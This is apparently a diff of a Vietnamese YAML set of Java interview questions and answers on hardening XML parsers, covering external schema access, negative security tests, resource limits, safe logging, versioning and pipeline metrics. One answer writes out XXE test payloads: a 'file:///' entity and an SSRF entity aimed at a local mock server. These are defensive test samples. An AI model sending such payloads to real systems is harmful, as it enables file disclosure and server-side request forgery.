+          - **Rủi ro khi để mặc định:** Một tài liệu XML độc hại có thể gắn `xsi:schemaLocation="urn:x http://attacker-or-internal/..."` khiến `Validator` tự động gửi HTTP request ra ngoài hoặc vào mạng nội bộ! Ngoài ra, bản thân `SchemaFactory` khi đọc XSD có `<xs:import>` cũng có thể gọi ra ngoài nếu không khóa.
+          - **Khóa trên `SchemaFactory` & `Validator`:**
+            1. Biên dịch `Schema` một lần từ tệp `.xsd` nằm sẵn trong `resources/` của ứng dụng (`Schema` là **thread-safe**, có thể cache dùng chung).
+            2. Đặt `ACCESS_EXTERNAL_DTD = ""` và `ACCESS_EXTERNAL_SCHEMA = ""` trên cả `SchemaFactory` (nếu XSD không import mạng ngoài) lẫn trên `Validator` tạo từ `schema.newValidator()`!
+            3. Nếu nhiều file XSD nội bộ `<xs:import>` lẫn nhau trong `classpath`, dùng `LSResourceResolver` ánh xạ cứng sang thư mục `classpath:/xsd/` và chặn mọi URI HTTP/file lạ.
+
+          **3. Ví dụ minh họa**
+          ```java
+          SchemaFactory sf = SchemaFactory.newInstance(XMLConstants.W3C_XML_SCHEMA_NS_URI);
+          sf.setProperty(XMLConstants.ACCESS_EXTERNAL_DTD, "");
+          sf.setProperty(XMLConstants.ACCESS_EXTERNAL_SCHEMA, "");
+          Schema schema = sf.newSchema(new StreamSource(localXsdStream));
+
+          Validator validator = schema.newValidator();
+          validator.setProperty(XMLConstants.ACCESS_EXTERNAL_DTD, "");
+          validator.setProperty(XMLConstants.ACCESS_EXTERNAL_SCHEMA, ""); // Bỏ qua hoàn toàn schemaLocation từ XML gửi lên
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy khóa `SchemaFactory` nhưng quên khóa `Validator`:** Thuộc tính `ACCESS_EXTERNAL_SCHEMA = ""` trên `SchemaFactory` chỉ bảo vệ lúc biên dịch XSD; lúc chạy `schema.newValidator()` vẫn phải đặt lại `ACCESS_EXTERNAL_DTD` và `ACCESS_EXTERNAL_SCHEMA = ""` trên chính `Validator` đó (nếu chưa bật `FEATURE_SECURE_PROCESSING`).
+          - **Nhớ `Schema` thread-safe còn `Validator` không thread-safe:** Cache `Schema` làm singleton để tăng tốc, nhưng gọi `schema.newValidator()` mới cho mỗi request.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ thiết kế bộ kiểm thử bảo mật XML bằng tài liệu chứa DTD, external entity và tham chiếu mạng để kiểm chứng cấu hình parser như thế nào?"
+        knowledge: "Kiểm thử phủ định bảo mật (negative security testing) cho mọi parser XML (DOM, SAX, StAX, JAXB, Validator, XSLT): chuẩn bị payload mẫu chứa `<!DOCTYPE ...>`, `SYSTEM \"file:///...\"`, tham chiếu HTTP tới mock server cục bộ và Billion Laughs để xác nhận parser từ chối ngay và không phát sinh kết nối mạng hay đọc tệp."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta viết bộ **Negative Security Tests** áp dụng cho **mọi điểm vào XML trong ứng dụng** (DOM, SAX, StAX, JAXB, Validator, XSLT) với 3 payload chuẩn: **XXE đọc file cục bộ**, **Blind XXE/SSRF gọi tới mock HTTP server cục bộ**, và **Billion Laughs**, khẳng định parser từ chối ngay và mock server nhận `0` lượt gọi.
+
+          **2. Ba kịch bản test bảo mật bắt buộc phải có**
+          - **Test 1 — Local File Disclosure XXE:** Gửi XML chứa `<!DOCTYPE x [<!ENTITY f SYSTEM "file:///...">]>` tới API/parser và khẳng định parser ném ngoại lệ từ chối DTD, đồng thời nội dung file không xuất hiện trong dữ liệu sau parse.
+          - **Test 2 — Out-of-Band / SSRF XXE:** Dựng một `HttpServer` giả lập ngay trong unit test (`localhost:<port>/xxe-hit`), nhúng URL đó vào `<!ENTITY % dtd SYSTEM ...>` và `xsi:schemaLocation`, khẳng định `hitCount.get() == 0`!
+          - **Test 3 — Billion Laughs DoS:** Gửi XML Bomb nhỏ (< 1 KB) với giới hạn timeout test ngắn (ví dụ `@Timeout(1)` giây), bảo đảm parser chặn ngay tức thì mà không ăn CPU/RAM.
+
+          **3. Ví dụ minh họa**
+          ```java
+          String ssrfPayload = "<!DOCTYPE r [<!ENTITY % x SYSTEM \"http://127.0.0.1:" + mockPort + "/hit\"> %x;]><r/>";
+          assertThrows(Exception.class, () -> xmlService.parseAndValidate(ssrfPayload));
+          assertEquals(0, mockServerHitCount.get()); // Chứng minh tuyệt đối không có kết nối mạng ra ngoài!
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Vì sao cần test bằng HTTP mock server thay vì chỉ `assertThrows`?** Một số cấu hình parser sai vẫn ném exception *sau khi* đã thử gọi ra mạng hoặc đọc xong DTD ngoài rồi mới lỗi — chỉ khi kiểm tra `mockServerHitCount == 0` mới chứng minh được parser đã chặn từ trước lúc mở kết nối!
+          - **Test trên tất cả các đường vào (entry points):** Đừng chỉ test mỗi hàm `parseXml()`; phải test cả luồng import Excel/SVG/SOAP hoặc hàm `XsltTransformer` và `JAXB Unmarshaller` nếu có.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Khi cần xử lý tệp XML không đáng tin cậy, bạn sẽ đặt giới hạn kích thước, độ sâu lồng nhau và thời gian xử lý ra sao?"
+        knowledge: "Phòng vệ tài nguyên theo chiều sâu cho pipeline tiếp nhận XML: kiểm tra kích thước byte tối đa trước khi parse (và tỷ lệ nén nếu nhận XML nén/ZIP), cấu hình giới hạn độ sâu lồng phần tử và tổng số nút/thuộc tính của parser JAXP (`jdk.xml.maxElementDepth`...), cùng đặt timeout cho tác vụ phân tích hoặc biến đổi."
+        answer: |
+          **1. Trả lời trực diện**
+          Với XML từ nguồn không đáng tin cậy, ta áp dụng **phòng vệ nhiều lớp (Defense in Depth)**: chặn kích thước byte tối đa trước khi chạm tới parser, cấu hình giới hạn cấu trúc bên trong parser JAXP (độ sâu thẻ, số thuộc tính), và đặt timeout ở tầng xử lý web/tác vụ.
+
+          **2. Ba tầng giới hạn tài nguyên cần cấu hình**
+          - **Lớp 1 — Kích thước luồng byte & Tỷ lệ giải nén (trước parser):** Giới hạn `Content-Length` trên gateway/Spring (`max-file-size`) và bọc `InputStream` bằng luồng đếm byte (`BoundedInputStream`) để ngắt ngay nếu vượt ngưỡng (ví dụ `10 MB`) kể cả khi chunked encoding hoặc giải nén GZIP/ZIP.
+          - **Lớp 2 — Giới hạn cấu trúc bên trong Parser:** Đặt các thuộc tính bảo vệ của JDK XML parser như `jdk.xml.maxElementDepth` (ví dụ tối đa `64` cấp lồng nhau chống tràn stack khi đệ quy), `jdk.xml.maxOccurLimit`, `jdk.xml.elementAttributeLimit` (chống thẻ chứa 100.000 thuộc tính).
+          - **Lớp 3 — Thời gian & Đồng thời:** Thực thi xử lý file nặng trong executor có timeout (ví dụ `5–10 giây`) và giới hạn số tác vụ XML chạy song song.
+
+          **3. Ví dụ minh họa**
+          ```java
+          DocumentBuilderFactory dbf = DocumentBuilderFactory.newInstance();
+          dbf.setFeature(XMLConstants.FEATURE_SECURE_PROCESSING, true);
+          dbf.setAttribute("jdk.xml.maxElementDepth", 64);         // Chặn XML lồng 5.000 cấp gây StackOverflow/DoS
+          dbf.setAttribute("jdk.xml.elementAttributeLimit", 100);  // Chặn 1 thẻ nhồi hàng chục nghìn attribute
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Độ sâu lồng nhau vẫn làm sập ứng dụng dù đã tắt DTD:** Kẻ tấn công chỉ cần gửi chuỗi `<a><a><a>...` lặp 50.000 lần (hoàn toàn không dùng `<!DOCTYPE>`!) là đủ làm tràn stack hoặc treo parser đệ quy nếu thiếu `maxElementDepth`.
+          - **Thử nghiệm giới hạn trước khi áp lên Prod:** Kiểm tra tài liệu XML hợp lệ sâu nhất thực tế của đối tác có độ sâu bao nhiêu (ví dụ `15` tầng) rồi đặt ngưỡng an toàn gấp ~3–4 lần (`50–64` tầng) để không chặn nhầm dữ liệu thật.
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Bạn sẽ thiết kế cơ chế ghi log lỗi phân tích XML đủ hữu ích mà không ghi toàn bộ dữ liệu nhạy cảm ra sao?"
+        knowledge: "Ghi log chẩn đoán an toàn khi parse/validate XML thất bại: chỉ ghi mã định danh yêu cầu, loại lỗi (well-formed, XSD violation, timeout), dòng/cột phát sinh và tên thẻ/quy tắc vi phạm; tránh dump nguyên văn tài liệu XML (có thể chứa PII, thông tin thẻ, token) và không trả chi tiết nội bộ parser về cho client bên ngoài."
+        answer: |
+          **1. Trả lời trực diện**
+          Khi parse hoặc validate XML lỗi, ta chỉ ghi log **siêu dữ liệu chẩn đoán có cấu trúc** (`correlationId`, giai đoạn lỗi, số dòng/cột và quy tắc XSD/tên thẻ vi phạm), **tuyệt đối không dump nguyên văn payload XML** ra log (tránh lộ PII/thẻ thanh toán) và chỉ trả mã lỗi an toàn về cho client.
+
+          **2. Phân tách Log chẩn đoán nội bộ vs Phản hồi cho Client**
+          - **Log nội bộ (Structured Log cho Dev/Ops):** Ghi `requestId`, `partnerId`, `stage` (`XXE_BLOCKED`, `WELL_FORMED_ERROR`, `XSD_VALIDATION_FAILED`), `line`, `column`, `violatedElement/constraint`. Nếu cần lưu mẫu debug trong môi trường kiểm soát, bắt buộc **che (redact)** các thẻ nhạy cảm trước khi lưu.
+          - **Phản hồi trả ra Client ngoài:** Trả `HTTP 400` kèm mã lỗi, vị trí dòng/cột và tên thẻ vi phạm hợp lý (khi là đối tác tin cậy); **không trả nguyên stack trace hay đường dẫn file nội bộ** của server.
+
+          **3. Ví dụ minh họa**
+          ```java
+          log.warn("XML_VALIDATION_FAILED corrId={} partner={} line={} col={} reason={}",
+                   corrId, partnerId, ex.getLineNumber(), ex.getColumnNumber(), sanitizeMsg(ex.getMessage()));
+          // TUYỆT ĐỐI KHÔNG: log.error("Failed XML payload: " + rawXmlString);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy thông báo lỗi của Xerces/JAXB có thể chứa dữ liệu người dùng:** Đôi khi `SAXParseException.getMessage()` trích lại giá trị sai (như `"Value '4532112233445566' is not facet-valid..."`) — cần kiểm tra/rút gọn hoặc chỉ lấy tên quy tắc/dòng cột nếu thẻ đó thuộc vùng dữ liệu nhạy cảm.
+          - **Log sự kiện nghi ngờ tấn công XXE ở mức cảnh báo bảo mật:** Nếu phát hiện `DOCTYPE is disallowed`, ghi log kèm IP/Client ID (không dump payload) để đội bảo mật theo dõi hành vi dò quét.
+        readmeRelated:
+          anchorList: []
+  - groupID: 10
+    groupName: "Tương thích phiên bản và đánh giá pipeline XML"
+    questions:
+      - index: 0
+        question: "Bạn sẽ so sánh cách xác minh tương thích giữa các phiên bản tài liệu khi kết hợp namespace, XSD và lớp Java JAXB như thế nào?"
+        knowledge: "Chiến lược quản lý phiên bản đồng bộ qua ba lớp hợp đồng XML: phiên bản hóa qua namespace URI (tạo gói/lớp JAXB tách biệt cho mỗi bản chính) so với giữ nguyên namespace và mở rộng trường tùy chọn trong XSD; kết hợp kiểm thử hồi quy chéo giữa XML phiên bản cũ/mới, XSD mục tiêu và bộ lớp JAXB."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta đồng bộ quản lý phiên bản qua cả **3 lớp (Namespace URI – XSD – Java JAXB DTO)** theo nguyên tắc: thay đổi **tương thích ngược** thì giữ nguyên namespace và thêm trường `minOccurs="0"`, còn thay đổi **phá vỡ hợp đồng** thì tăng phiên bản trong namespace URI và tách gói/lớp JAXB riêng cho bản mới.
+
+          **2. Bảng so sánh hai chiến lược Versioning cho hệ sinh thái XML**
+          | Chiến lược | Khi nào dùng | Tác động lên XSD & JAXB |
+          | :--- | :--- | :--- |
+          | **Giữ nguyên Namespace + Mở rộng tùy chọn** | Thay đổi nhỏ (thêm thẻ `minOccurs="0"`, thuộc tính `optional`) | 1 bộ XSD & 1 bộ lớp JAXB; kiểm thử XML `v1.0` cũ unmarshal thành công trên `v1.1` |
+          | **Đổi Namespace URI (`.../v1` $\rightarrow$ `.../v2`)** | Đổi cấu trúc cây, xóa/đổi tên thẻ, đổi trường từ optional sang required | Tách package Java riêng (`com.corp.order.v1` vs `v2`) từ 2 tệp XSD, định tuyến theo `namespaceURI` gốc |
+
+          **3. Ví dụ minh họa**
+          ```text
+          Ma trận kiểm thử hồi quy chéo (Cross-Version Matrix):
+            - Test 1: XML v1.0 -> Validate XSD v1.1 (tương thích ngược) -> Unmarshal JAXB v1.1 -> PASS
+            - Test 2: XML v2.0 (namespace mới) -> Router đọc root namespaceURI -> Giao cho JAXB v2 + XSD v2 -> PASS
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy sửa tay lớp JAXB sinh từ XSD:** Nếu dùng `xjc` sinh lớp từ XSD rồi lại sửa tay trực tiếp trong thư mục `generated-sources`, lần build sau code sửa tay sẽ bị ghi đè — luôn giữ lớp sinh ở package riêng và dùng Mapper chuyển sang Domain Model.
+          - **Lưu ý thuộc tính `version="1.1"` vs đổi Namespace:** Nếu chỉ đổi thuộc tính `version` mà không đổi cấu trúc bắt buộc thì giữ nguyên namespace; chỉ đổi namespace khi hợp đồng cấu trúc không còn tương thích với bản cũ.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ đánh giá hiệu quả của một pipeline đọc, xác thực, truy vấn và biến đổi XML bằng những chỉ số về độ đúng, bộ nhớ và hiệu năng nào?"
+        knowledge: "Bộ chỉ số đánh giá toàn diện pipeline XML: độ đúng (tỷ lệ vượt qua round-trip, giữ nguyên UTF-8/namespace, chặn 100% payload XXE), bộ nhớ (đỉnh heap/RSS theo kích thước tệp đầu vào khi so DOM với StAX/SAX, áp lực GC), và hiệu năng (thời gian parse/validate/transform trên tài liệu chuẩn, chi phí biên dịch lại `Schema`/`XPath`/`Templates` so với tái sử dụng)."
+        answer: |
+          **1. Trả lời trực diện**
+          Một pipeline XML sản xuất được đánh giá toàn diện trên **3 trụ cột chỉ số**: **Độ đúng & An toàn** (round-trip, UTF-8, chặn 100% XXE), **Bộ nhớ & GC** (đỉnh heap theo kích thước tệp, tỷ lệ phân bổ RAM giữa DOM vs StAX), và **Hiệu năng thông lượng** (`p50/p95` theo từng pha + tỷ lệ tái sử dụng `Schema`/`Templates`/`JAXBContext`).
+
+          **2. Bảng chỉ số đánh giá Pipeline XML**
+          | Trụ cột | Chỉ số đo lường cụ thể | Tối ưu / Ngưỡng tham chiếu |
+          | :--- | :--- | :--- |
+          | **1. Độ đúng & Bảo mật** | Tỷ lệ pass bộ test XSD + round-trip + UTF-8 + negative XXE/SSRF/XML Bomb | `100%` chặn payload XXE/SSRF (`0` kết nối ngoài); `0` lỗi mất dấu tiếng Việt |
+          | **2. Bộ nhớ (Heap & GC)** | Đỉnh Heap (MB) / Kích thước file XML (MB) (`Heap Ratio`) & thời gian GC pause | StAX streaming giữ heap gần như hằng số (`O(1)`) thay vì phình `5–10x` như DOM |
+          | **3. Hiệu năng xử lý** | `p95` thời gian tách theo pha: `validateMs`, `parse/unmarshalMs`, `transformMs` | Cache singleton `Schema`, `Templates`, `JAXBContext` để tránh compile lặp lại mỗi request |
+
+          **3. Ví dụ minh họa**
+          ```text
+          Đo benchmark trên tệp XML 50 MB (50.000 hóa đơn):
+            - Trước (DOM + biên dịch XSD mỗi lần): Peak Heap = 680 MB, p95 = 4.2s
+            - Sau (Cache Schema/JAXBContext + StAX tách từng <Order>): Peak Heap = 45 MB, p95 = 0.65s
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Đo riêng từng giai đoạn (Validate vs Parse vs Transform):** Nhiều khi pipeline chậm không phải do StAX/JAXB đọc chậm mà do biên dịch lại `SchemaFactory.newSchema()` hoặc `TransformerFactory.newTemplates()` ở mỗi request, hoặc do `Validator` đọc lặp lại luồng byte hai lần mà không ghép `SAXSource`/`StAX` một lượt.
+          - **Đừng chỉ benchmark trên file 5 KB:** Luôn đo thêm trên ngưỡng kích thước lớn nhất dự kiến trong thực tế (ví dụ 50–100 MB) để lộ sớm áp lực GC của DOM hoặc lỗi tràn buffer.
+        readmeRelated:
+          anchorList: []
